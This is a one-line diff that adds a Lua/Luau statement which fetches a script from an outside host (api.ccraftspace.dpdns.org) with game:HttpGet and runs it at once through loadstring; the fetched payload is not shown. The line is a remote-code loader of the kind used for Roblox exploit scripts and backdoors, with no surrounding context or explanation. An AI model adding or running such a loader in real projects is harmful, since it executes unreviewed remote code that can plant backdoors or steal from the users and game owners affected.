@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.ccraftspace.dpdns.org/p/4c168466467640ac85ff952b2ad0fd20"))()
